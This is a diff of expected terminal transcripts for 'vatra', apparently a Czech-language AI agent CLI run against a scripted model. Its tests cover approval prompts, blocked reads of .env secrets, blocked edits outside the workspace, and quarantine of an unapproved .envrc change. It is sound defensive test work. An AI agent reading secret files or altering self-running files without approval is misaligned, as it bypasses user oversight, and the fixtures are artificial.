-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys '\x04' at 0.7 s
+>>> keys '\x04' at 0.6 s
 ^D<08><08>Bez odpovědi. Zamítnuto.
-Zakázáno: Úprava .envrc, přidané řádky: 1, odstraněné: 1. Důvod: řekli jste ne.
 odpověď: Done.
-Konec. Jeden krok jste zamítli.
+Konec.
 
-[exit 3, 0.74 s]
+[exit 3, 0.7 s]
 ```
 
 ## 21-ctrl-c-approval
@@ -665,23 +658,23 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys '\x03' at 0.7 s
+>>> keys '\x03' at 0.6 s
 ^CBez odpovědi. Zamítnuto.
 Zastaveno.
 
-[exit 130, 0.73 s]
+[exit 130, 0.67 s]
 ```
 
 ## 22-ctrl-c-bare-prompt
 
 ```text
 $ vatra
-Napište úlohu a stiskněte Enter. Prázdný řádek ukončí program. Každá úloha začíná znovu.
+Napište úlohu a stiskněte Enter. Prázdný řádek program ukončí. Úlohy na sebe nenavazují.
 >>> keys '\x03' at 0.4 s
 ^C
 [exit 130, 0.4 s]
@@ -695,7 +688,7 @@ Model: scripted
 >>> keys '\x03' at 2.0 s
 ^CZastaveno.
 
-[exit 130, 2.2 s]
+[exit 130, 2.25 s]
 ```
 
 ## 24-ctrl-c-streaming
@@ -704,11 +697,11 @@ Model: scripted
 $ vatra 'do it'
 Model: scripted
 odpověď: One sentence.
->>> keys '\x03' at 0.8 s
+>>> keys '\x03' at 0.9 s
 ^Codpověď: Half of the next
 Zastaveno.
 
-[exit 130, 1.01 s]
+[exit 130, 1.02 s]
 ```
 
 ## 25-ctrl-c-command
@@ -716,12 +709,12 @@ Zastaveno.
 ```text
 $ vatra 'do it'
 Model: scripted
-Spuštění sleep 20
+Spuštění příkazu: sleep 20
 >>> keys '\x03' at 3.0 s
-^CNepodařilo se: Spuštění sleep 20
+^CNepodařilo se: Spuštění příkazu: sleep 20
 Zastaveno.
 
-[exit 130, 3.21 s]
+[exit 130, 3.23 s]
 ```
 
 ## 26-pipe-and-approve-later
@@ -735,29 +728,30 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Tady nemá kdo odpovědět, proto se nic neudělalo.
-Rozhodněte v terminálu příkazem: vatra approve 1a2c8d43519-2552-0
+Rozhodněte v terminálu příkazem: vatra approve 1a2c8e9ed05-5b83-0
+Číslo můžete vynechat: vatra approve
 
-[exit 2, 0.4 s]
+[exit 2, 0.37 s]
 
 $ vatra tasks
-Úloha 1a2c8d43519-2552-0: čeká na schválení. Začátek 2026-12-30 21:21 UTC. do it
+Úloha 1a2c8e9ed05-5b83-0: čeká na schválení. Začátek 2026-12-30 21:45 UTC. do it
 
-[exit 0, 0.48 s]
+[exit 0, 0.17 s]
 
 $ vatra approve  (no terminal)
 [stderr] Ke schválení je potřeba terminál. Spusťte v terminálu: vatra approve
 
-[exit 2, 0.18 s]
+[exit 2, 0.11 s]
 
 $ vatra approve 99999
 Chyba: taková úloha neexistuje
 
-[exit 1, 0.42 s]
+[exit 1, 0.18 s]
 
 $ vatra approve
 Model: scripted
@@ -767,24 +761,23 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys 'ne\n' at 0.4 s
+>>> keys 'ne\n' at 0.3 s
 ne
 Zamítnuto.
-Zakázáno: Úprava .envrc, přidané řádky: 1, odstraněné: 1. Důvod: řekli jste ne.
 odpověď: Done.
-Konec. Jeden krok jste zamítli.
+Konec.
 
-[exit 3, 0.58 s]
+[exit 3, 0.4 s]
 
 $ vatra approve
 Chyba: Žádná úloha nečeká na schválení.
 
-[exit 1, 0.27 s]
+[exit 1, 0.21 s]
 ```
 
 ## 27-undo
@@ -793,7 +786,7 @@ Chyba: Žádná úloha nečeká na schválení.
 $ vatra undo
 Chyba: není co vrátit
 
-[exit 1, 0.23 s]
+[exit 1, 0.25 s]
 
 $ vatra 'do it'
 Model: scripted
@@ -803,29 +796,29 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys 'ano\n' at 0.5 s
+>>> keys 'ano\n' at 0.2 s
 ano
 Schváleno.
-Úprava .envrc, přidané řádky: 1, odstraněné: 1
+Úprava souboru .envrc, přidané řádky: 1, odstraněné: 1
 odpověď: Changed.
 Hotovo.
 
-[exit 0, 0.65 s]
+[exit 0, 0.37 s]
 
 $ vatra undo
 Obnoveno: .envrc
 
-[exit 0, 0.27 s]
+[exit 0, 0.17 s]
 
 $ vatra undo
 Chyba: není co vrátit
 
-[exit 1, 0.4 s]
+[exit 1, 0.19 s]
 ```
 
 ## 28-undo-changed-since
@@ -833,11 +826,11 @@ Chyba: není co vrátit
 ```text
 $ vatra 'do it'
 Model: scripted
-Úprava notes.md, přidané řádky: 1, odstraněné: 1
+Úprava souboru notes.md, přidané řádky: 1, odstraněné: 1
 odpověď: Changed.
 Hotovo.
 
-[exit 0, 0.82 s]
+[exit 0, 0.52 s]
 
 $ echo more >> notes.md
 
@@ -845,12 +838,12 @@ $ vatra undo
 Chyba: tyto soubory se mezitím změnily, nic se nevrátilo: notes.md
 Chcete-li tyto soubory uložit a přesto obnovit, spusťte: vatra undo --force
 
-[exit 1, 0.39 s]
+[exit 1, 0.24 s]
 
 $ vatra undo --force
 Obnoveno: notes.md
 
-[exit 0, 0.41 s]
+[exit 0, 0.31 s]
 ```
 
 ## 29-tasks-stop-journal
@@ -859,130 +852,131 @@ Obnoveno: notes.md
 $ vatra tasks
 Nejsou žádné úlohy.
 
-[exit 0, 0.22 s]
+[exit 0, 0.23 s]
 
 $ vatra journal verify
-Deník je celý. Hlava: 0000000000000000000000000000000000000000000000000000000000000000
+Deník je prázdný.
 
-[exit 0, 0.43 s]
+[exit 0, 0.16 s]
 
 $ vatra 'summarize notes.md'
 Model: scripted
 odpověď: Short.
 Hotovo.
 
-[exit 0, 0.44 s]
+[exit 0, 0.34 s]
 
 $ vatra 'read the other file and tell me everything about it, please, in as much detail as you can manage today'  (no terminal)
 [stderr] Model: scripted
 [stderr] Je potřeba schválení.
 Vatra chce číst soubor mimo složku.
 Soubor: TOP/other.txt
-Odejde: nic neopustí počítač
-Proč se ptáme: soubor je mimo složku
+Údaje k odeslání: žádné
+Důvod dotazu: soubor je mimo složku
 V úloze se četl cizí obsah: ne
 Lze vrátit: ano
 Tady nemá kdo odpovědět, proto se nic neudělalo.
-Rozhodněte v terminálu příkazem: vatra approve 1a2c8d43a4d-258a-0
+Rozhodněte v terminálu příkazem: vatra approve 1a2c8e9f0e0-5bab-0
+Číslo můžete vynechat: vatra approve
 
-[exit 2, 0.46 s]
+[exit 2, 0.47 s]
 
 $ vatra tasks
-Úloha 1a2c8d43a4d-258a-0: čeká na schválení. Začátek 2026-12-30 21:21 UTC. read the other file and tell me everything about it, please, in as much detail as you can manage tod...
-Úloha 1a2c8d438bb-2573-0: hotová. Začátek 2026-12-30 21:21 UTC. summarize notes.md
+Úloha 1a2c8e9f0e0-5bab-0: čeká na schválení. Začátek 2026-12-30 21:45 UTC. read the other file and tell me everything about it, please, in as much detail as you can manage tod...
+Úloha 1a2c8e9ef1c-5b9b-0: hotová. Začátek 2026-12-30 21:45 UTC. summarize notes.md
 
-[exit 0, 0.25 s]
+[exit 0, 0.19 s]
 
 $ vatra stop
 Zastavené úlohy: 0
 
-[exit 0, 0.24 s]
+[exit 0, 0.31 s]
 
 $ vatra journal verify
-Deník je celý. Hlava: 1e2f1a0604c24903e775364cb17a61a09d2d897557a5b71719f904732f1a807b
+Deník je v pořádku. Kontrolní otisk: 0a2c42616fdd9c627e18f0e0e5c40a38067a5cbd9d5cc8f9b7a3d3bb74b5e4d5
 
-[exit 0, 0.19 s]
+[exit 0, 0.24 s]
 
 $ vatra journal verify --head 00
 Chyba: chybí konec deníku
 
-[exit 1, 0.23 s]
+[exit 1, 0.34 s]
 ```
 
 ## 30-doctor-models
 
 ```text
 $ vatra doctor
-Model: Model v tomto počítači: scripted (llama-server)
+Model v tomto počítači: scripted (llama-server)
 Izolace: funguje. Příkazy běží odděleně.
-Úložiště klíčů: systémové úložiště klíčů nelze použít: it did not answer as expected
+systémové úložiště klíčů nelze použít: neodpovědělo podle očekávání
 Deník: zatím žádný
 
-[exit 0, 1.12 s]
+[exit 0, 1.0 s]
 
 $ vatra models
 Model v tomto počítači: scripted (llama-server)
 Velikost kontextu v tokenech: 8192
-Zkouška: nedělal ji. Model pracuje se známkou B.
-systémové úložiště klíčů nelze použít: it did not answer as expected
+Zkouška: model ji ještě neabsolvoval. Pracuje se známkou B.
+systémové úložiště klíčů nelze použít: neodpovědělo podle očekávání
 
-[exit 0, 0.21 s]
+[exit 0, 0.16 s]
 
 $ vatra models --key openai
 Chyba: Podporovaný je jen poskytovatel anthropic.
 
-[exit 1, 0.12 s]
+[exit 1, 0.13 s]
 
 $ vatra models --forget openai
 Chyba: Podporovaný je jen poskytovatel anthropic.
 
-[exit 1, 0.14 s]
+[exit 1, 0.1 s]
 
 $ vatra models --key anthropic  (no terminal)
-[stderr] Chyba: Toto potřebuje terminál. Úlohu přes rouru zadáte příkazem: vatra -
+[stderr] Chyba: K uložení klíče je potřeba terminál. Nic se neuložilo.
 
-[exit 64, 0.11 s]
+[exit 64, 0.08 s]
 ```
 
 ## 31-exam
 
 ```text
 $ vatra models --exam
-Hotové testy zkoušky: 1
-Hotové testy zkoušky: 2
-Hotové testy zkoušky: 3
-Hotové testy zkoušky: 4
-Hotové testy zkoušky: 5
-Hotové testy zkoušky: 6
-Hotové testy zkoušky: 7
-Hotové testy zkoušky: 8
-Hotové testy zkoušky: 9
-Hotové testy zkoušky: 10
-Hotové testy zkoušky: 11
-Hotové testy zkoušky: 12
-Hotové testy zkoušky: 13
-Hotové testy zkoušky: 14
-Hotové testy zkoušky: 15
-Hotové testy zkoušky: 16
-Hotové testy zkoušky: 17
-Hotové testy zkoušky: 18
-Hotové testy zkoušky: 19
-Hotové testy zkoušky: 20
-Hotové testy zkoušky: 21
-Hotové testy zkoušky: 22
-Hotové testy zkoušky: 23
-Hotové testy zkoušky: 24
+Zkouška: hotový test 1 z 24.
+Zkouška: hotový test 2 z 24.
+Zkouška: hotový test 3 z 24.
+Zkouška: hotový test 4 z 24.
+Zkouška: hotový test 5 z 24.
+Zkouška: hotový test 6 z 24.
+Zkouška: hotový test 7 z 24.
+Zkouška: hotový test 8 z 24.
+Zkouška: hotový test 9 z 24.
+Zkouška: hotový test 10 z 24.
+Zkouška: hotový test 11 z 24.
+Zkouška: hotový test 12 z 24.
+Zkouška: hotový test 13 z 24.
+Zkouška: hotový test 14 z 24.
+Zkouška: hotový test 15 z 24.
+Zkouška: hotový test 16 z 24.
+Zkouška: hotový test 17 z 24.
+Zkouška: hotový test 18 z 24.
+Zkouška: hotový test 19 z 24.
+Zkouška: hotový test 20 z 24.
+Zkouška: hotový test 21 z 24.
+Zkouška: hotový test 22 z 24.
+Zkouška: hotový test 23 z 24.
+Zkouška: hotový test 24 z 24.
 Známka ze zkoušky C. Úspěšné testy: 0 z 24.
 
-[exit 0, 0.62 s]
+[exit 0, 0.52 s]
 
 $ vatra models
 Model v tomto počítači: scripted (llama-server)
 Velikost kontextu v tokenech: 8192
 Známka ze zkoušky C. Úspěšné testy: 0 z 24.
-systémové úložiště klíčů nelze použít: it did not answer as expected
+systémové úložiště klíčů nelze použít: neodpovědělo podle očekávání
 
-[exit 0, 0.14 s]
+[exit 0, 0.21 s]
 ```
 
 ## 32-limit-steps
@@ -990,49 +984,49 @@ systémové úložiště klíčů nelze použít: it did not answer as expected
 ```text
 $ vatra 'do it'
 Model: scripted
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
 Poznámka: Využito je 80 procent limitu: počet kroků.
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
-Hledání v 
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
+Hledání v této složce
 Chyba: úloha dosáhla limitu: počet kroků
 
-[exit 1, 2.8 s]
+[exit 1, 3.06 s]
 ```
 
 ## 33-repeating
@@ -1040,11 +1034,11 @@ Chyba: úloha dosáhla limitu: počet kroků
 ```text
 $ vatra 'do it'
 Model: scripted
-Čtení notes.md
-Čtení notes.md
+Čtení souboru notes.md
+Čtení souboru notes.md
 Chyba: model stále žádá totéž
 
-[exit 1, 0.78 s]
+[exit 1, 0.55 s]
 ```
 
 ## 34-loading
@@ -1054,7 +1048,7 @@ $ vatra 'do it'
 Model: scripted
 Chyba: model se ještě načítá. Zkuste to za chvíli.
 
-[exit 1, 0.49 s]
+[exit 1, 0.43 s]
 ```
 
 ## 35-busy-1s
@@ -1064,7 +1058,7 @@ $ vatra 'do it'
 Model: scripted
 Chyba: příliš mnoho požadavků. Zkuste to za 1 sekundu.
 
-[exit 1, 0.45 s]
+[exit 1, 0.53 s]
 ```
 
 ## 36-busy-3s
@@ -1074,7 +1068,7 @@ $ vatra 'do it'
 Model: scripted
 Chyba: příliš mnoho požadavků. Zkuste to za 3 sekundy.
 
-[exit 1, 0.46 s]
+[exit 1, 0.51 s]
 ```
 
 ## 37-busy-25s
@@ -1084,7 +1078,7 @@ $ vatra 'do it'
 Model: scripted
 Chyba: příliš mnoho požadavků. Zkuste to za 25 sekund.
 
-[exit 1, 0.42 s]
+[exit 1, 0.47 s]
 ```
 
 ## 38-busy
@@ -1094,7 +1088,7 @@ $ vatra 'do it'
 Model: scripted
 Chyba: příliš mnoho požadavků. Zkuste to později.
 
-[exit 1, 0.46 s]
+[exit 1, 0.48 s]
 ```
 
 ## 39-unauthorized
@@ -1104,7 +1098,7 @@ $ vatra 'do it'
 Model: scripted
 Chyba: klíč chybí nebo nebyl přijat. Uložte ho příkazem: vatra models --key anthropic
 
-[exit 1, 0.45 s]
+[exit 1, 0.65 s]
 ```
 
 ## 40-server-error
@@ -1112,9 +1106,9 @@ Chyba: klíč chybí nebo nebyl přijat. Uložte ho příkazem: vatra models --k
 ```text
 $ vatra 'do it'
 Model: scripted
-Chyba: odpověď nešlo přečíst: status 500
+Chyba: modelový server odpověděl stavem 500
 
-[exit 1, 0.42 s]
+[exit 1, 0.66 s]
 ```
 
 ## 41-garbage
@@ -1122,9 +1116,9 @@ Chyba: odpověď nešlo přečíst: status 500
 ```text
 $ vatra 'do it'
 Model: scripted
-Chyba: odpověď nešlo přečíst: the engine sent data that is not valid
+Chyba: odpověď modelového serveru nešlo přečíst
 
-[exit 1, 0.48 s]
+[exit 1, 0.72 s]
 ```
 
 ## 42-cut-off
@@ -1135,7 +1129,7 @@ Model: scripted
 odpověď: Half a sent
 Chyba: odpověď se přerušila
 
-[exit 1, 0.5 s]
+[exit 1, 0.7 s]
 ```
 
 ## 43-too-long
@@ -1145,7 +1139,7 @@ $ vatra 'do it'
 Model: scripted
 Chyba: rozhovor je pro tento model příliš dlouhý
 
-[exit 1, 0.5 s]
+[exit 1, 0.8 s]
 ```
 
 ## 44-answer-too-long
@@ -1156,7 +1150,7 @@ Model: scripted
 odpověď: Half
 Chyba: odpověď je delší než limit
 
-[exit 1, 0.6 s]
+[exit 1, 0.84 s]
 ```
 
 ## 45-no-answer
@@ -1164,9 +1158,10 @@ Chyba: odpověď je delší než limit
 ```text
 $ vatra 'do it'
 Model: scripted
+Model nedal žádnou odpověď.
 Hotovo.
 
-[exit 0, 0.51 s]
+[exit 0, 0.76 s]
 ```
 
 ## 46-denied-and-failed
@@ -1174,16 +1169,16 @@ Hotovo.
 ```text
 $ vatra 'do it'
 Model: scripted
-Zakázáno: Čtení .env. Důvod: soubor může obsahovat tajemství.
-Zakázáno: Úprava TOP/other.txt, přidané řádky: 0, odstraněné: 0. Důvod: soubory mimo složku nelze měnit.
-Zakázáno: Neznámý nástroj delete. Důvod: takový nástroj neexistuje.
-Hledání v 
-Spuštění exit 3
-Nepodařilo se: Spuštění exit 3
+Zakázáno: Čtení souboru .env. Důvod: soubor může obsahovat tajemství.
+Zakázáno: Úprava souboru TOP/other.txt. Důvod: soubory mimo složku nelze měnit.
+Zakázáno: Použití neznámého nástroje delete. Důvod: takový nástroj neexistuje.
+Hledání v této složce
+Spuštění příkazu: exit 3
+Nepodařilo se: Spuštění příkazu: exit 3
 odpověď: That is all.
 Hotovo.
 
-[exit 0, 2.3 s]
+[exit 0, 2.37 s]
 ```
 
 ## 47-run-reverted-and-not-undoable
@@ -1191,53 +1186,53 @@ Hotovo.
 ```text
 $ vatra 'do it'
 Model: scripted
-Spuštění echo 'echo hi' >> .envrc; echo hi > made.txt
+Spuštění příkazu: echo 'echo hi' >> .envrc; echo hi > made.txt
 Poznámka: Vatra vrátila změny v souborech, které jiné programy spouštějí samy: .envrc. Změněné verze jsou uložené v TOP/home/.vatra/quarantine/4.
 odpověď: Ran.
 Hotovo.
 
-[exit 0, 1.97 s]
+[exit 0, 2.3 s]
 ```
 
 ## 48-json
 
 ```text
 $ vatra --json 'do it'
-{"v":1,"seq":1,"task":"1a2c8d440ce-25c3-0","type":"started","workspace":"WORK","model":"scripted"}
-{"v":1,"seq":2,"task":"1a2c8d440ce-25c3-0","type":"tool_started","effect":{"effect":"read","target":{"root":"workspace","path":"WORK/notes.md","shown":"notes.md","links":1}}}
-{"v":1,"seq":3,"task":"1a2c8d440ce-25c3-0","type":"tool_finished","effect":{"effect":"read","target":{"root":"workspace","path":"WORK/notes.md","shown":"notes.md","links":1}},"ok":true}
-{"v":1,"seq":4,"task":"1a2c8d440ce-25c3-0","type":"text","text":"Short answer."}
-{"v":1,"seq":5,"task":"1a2c8d440ce-25c3-0","type":"finished","exit":"done"}
+{"v":1,"seq":1,"task":"1a2c8e9f844-5bdc-0","type":"started","workspace":"WORK","model":"scripted"}
+{"v":1,"seq":2,"task":"1a2c8e9f844-5bdc-0","type":"tool_started","effect":{"effect":"read","target":{"root":"workspace","path":"WORK/notes.md","shown":"notes.md","links":1}}}
+{"v":1,"seq":3,"task":"1a2c8e9f844-5bdc-0","type":"tool_finished","effect":{"effect":"read","target":{"root":"workspace","path":"WORK/notes.md","shown":"notes.md","links":1}},"ok":true}
+{"v":1,"seq":4,"task":"1a2c8e9f844-5bdc-0","type":"text","text":"Short answer."}
+{"v":1,"seq":5,"task":"1a2c8e9f844-5bdc-0","type":"finished","exit":"done"}
 
-[exit 0, 0.69 s]
+[exit 0, 0.86 s]
 ```
 
 ## 49-json-approval
 
 ```text
 $ vatra --json 'do it'
-{"v":1,"seq":1,"task":"1a2c8d44119-25c6-0","type":"started","workspace":"WORK","model":"scripted"}
-{"v":1,"seq":2,"task":"1a2c8d44119-25c6-0","type":"approval_needed","request":{"effect":{"effect":"edit","target":{"root":"workspace","path":"WORK/.envrc","shown":".envrc","links":1},"before":[153,2,253,224,227,4,55,99,86,217,98,38,255,7,159,71,222,244,170,15,18,86,73,131,11,233,128,76,71,132,137,196],"after":[40,180,176,99,119,225,103,169,50,158,248,144,74,5,246,163,183,138,229,134,162,25,47,199,97,145,172,51,134,70,4,16],"added":1,"removed":1},"reason":"starts_by_itself","reversible":true,"tainted":false}}
+{"v":1,"seq":1,"task":"1a2c8e9f927-5be1-0","type":"started","workspace":"WORK","model":"scripted"}
+{"v":1,"seq":2,"task":"1a2c8e9f927-5be1-0","type":"approval_needed","request":{"effect":{"effect":"edit","target":{"root":"workspace","path":"WORK/.envrc","shown":".envrc","links":1},"before":[153,2,253,224,227,4,55,99,86,217,98,38,255,7,159,71,222,244,170,15,18,86,73,131,11,233,128,76,71,132,137,196],"after":[40,180,176,99,119,225,103,169,50,158,248,144,74,5,246,163,183,138,229,134,162,25,47,199,97,145,172,51,134,70,4,16],"added":1,"removed":1},"reason":"starts_by_itself","reversible":true,"tainted":false}}
 <07>Je potřeba schválení.
 Vatra chce upravit soubor.
 Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
 >>> keys 'ano\n' at 1.0 s
 ano
 Schváleno.
-{"v":1,"seq":3,"task":"1a2c8d44119-25c6-0","type":"tool_started","effect":{"effect":"edit","target":{"root":"workspace","path":"WORK/.envrc","shown":".envrc","links":1},"before":[153,2,253,224,227,4,55,99,86,217,98,38,255,7,159,71,222,244,170,15,18,86,73,131,11,233,128,76,71,132,137,196],"after":[40,180,176,99,119,225,103,169,50,158,248,144,74,5,246,163,183,138,229,134,162,25,47,199,97,145,172,51,134,70,4,16],"added":1,"removed":1}}
-{"v":1,"seq":4,"task":"1a2c8d44119-25c6-0","type":"tool_finished","effect":{"effect":"edit","target":{"root":"workspace","path":"WORK/.envrc","shown":".envrc","links":1},"before":[153,2,253,224,227,4,55,99,86,217,98,38,255,7,159,71,222,244,170,15,18,86,73,131,11,233,128,76,71,132,137,196],"after":[40,180,176,99,119,225,103,169,50,158,248,144,74,5,246,163,183,138,229,134,162,25,47,199,97,145,172,51,134,70,4,16],"added":1,"removed":1},"ok":true}
-{"v":1,"seq":5,"task":"1a2c8d44119-25c6-0","type":"text","text":"Done."}
-{"v":1,"seq":6,"task":"1a2c8d44119-25c6-0","type":"finished","exit":"done"}
+{"v":1,"seq":3,"task":"1a2c8e9f927-5be1-0","type":"tool_started","effect":{"effect":"edit","target":{"root":"workspace","path":"WORK/.envrc","shown":".envrc","links":1},"before":[153,2,253,224,227,4,55,99,86,217,98,38,255,7,159,71,222,244,170,15,18,86,73,131,11,233,128,76,71,132,137,196],"after":[40,180,176,99,119,225,103,169,50,158,248,144,74,5,246,163,183,138,229,134,162,25,47,199,97,145,172,51,134,70,4,16],"added":1,"removed":1}}
+{"v":1,"seq":4,"task":"1a2c8e9f927-5be1-0","type":"tool_finished","effect":{"effect":"edit","target":{"root":"workspace","path":"WORK/.envrc","shown":".envrc","links":1},"before":[153,2,253,224,227,4,55,99,86,217,98,38,255,7,159,71,222,244,170,15,18,86,73,131,11,233,128,76,71,132,137,196],"after":[40,180,176,99,119,225,103,169,50,158,248,144,74,5,246,163,183,138,229,134,162,25,47,199,97,145,172,51,134,70,4,16],"added":1,"removed":1},"ok":true}
+{"v":1,"seq":5,"task":"1a2c8e9f927-5be1-0","type":"text","text":"Done."}
+{"v":1,"seq":6,"task":"1a2c8e9f927-5be1-0","type":"finished","exit":"done"}
 
-[exit 0, 1.38 s]
+[exit 0, 1.19 s]
 ```
 
 ## 50-quiet
@@ -1250,17 +1245,17 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
 >>> keys 'ano\n' at 0.9 s
 ano
 Schváleno.
 odpověď: Changed the port.
 
-[exit 0, 1.28 s]
+[exit 0, 1.15 s]
 ```
 
 ## 51-quiet-slow
@@ -1268,10 +1263,10 @@ odpověď: Changed the port.
 ```text
 $ vatra -q 'do it'
 
-~~ 33.5 s with no output ~~
+~~ 33.6 s with no output ~~
 odpověď: Here.
 
-[exit 0, 33.56 s]
+[exit 0, 33.67 s]
 ```
 
 ## 52-verbose
@@ -1286,20 +1281,20 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
 >>> keys 'ano\n' at 0.9 s
 ano
 Schváleno.
-Úprava .envrc, přidané řádky: 1, odstraněné: 1
-Hotový krok: Úprava .envrc, přidané řádky: 1, odstraněné: 1
+Úprava souboru .envrc, přidané řádky: 1, odstraněné: 1
+Hotový krok: Úprava souboru .envrc, přidané řádky: 1, odstraněné: 1
 odpověď: Done.
 Hotovo.
 
-[exit 0, 1.32 s]
+[exit 0, 1.06 s]
 ```
 
 ## 53-plain
@@ -1313,19 +1308,19 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
 >>> keys 'ano\n' at 0.8 s
 ano
 Schváleno.
-Úprava .envrc, přidané řádky: 1, odstraněné: 1
+Úprava souboru .envrc, přidané řádky: 1, odstraněné: 1
 odpověď: Done.
 Hotovo.
 
-[exit 0, 1.04 s]
+[exit 0, 1.06 s]
 ```
 
 ## 54-tee
@@ -1333,28 +1328,32 @@ Hotovo.
 ```text
 $ vatra 'do it' | tee out.txt
 Model: scripted
-Čtení notes.md
-The meeting was about the budget. The budget is 40 euro, e.g. for food. Three points follow:
-1. Book the room.
-2. Send the invitation.
-3. Bring 2.5 kg of coffee.
-` ` `
-cp notes.md notes.bak
-` ` `
-This parHotovo.
-
+Čtení souboru notes.md
+odpověď: The meeting was about the budget.
+odpověď: The budget is 40 euro, e.g. for food.
+odpověď: Three points follow:
+odpověď: 1. Book the room.
+odpověď: 2. Send the invitation.
+odpověď: 3. Bring 2.5 kg of coffee.
+odpověď: ` ` `
+odpověď: cp notes.md notes.bak
+odpověď: ` ` `
+Hotovo.
+odpověď: This par
 
 [exit 0, 1.1 s]
 
 [file out.txt]
-The meeting was about the budget. The budget is 40 euro, e.g. for food. Three points follow:
-1. Book the room.
-2. Send the invitation.
-3. Bring 2.5 kg of coffee.
-` ` `
-cp notes.md notes.bak
-` ` `
-This par
+odpověď: The meeting was about the budget.
+odpověď: The budget is 40 euro, e.g. for food.
+odpověď: Three points follow:
+odpověď: 1. Book the room.
+odpověď: 2. Send the invitation.
+odpověď: 3. Bring 2.5 kg of coffee.
+odpověď: ` ` `
+odpověď: cp notes.md notes.bak
+odpověď: ` ` `
+odpověď: This par
 
 ```
 
@@ -1369,15 +1368,17 @@ Soubor: WORK/.envrc
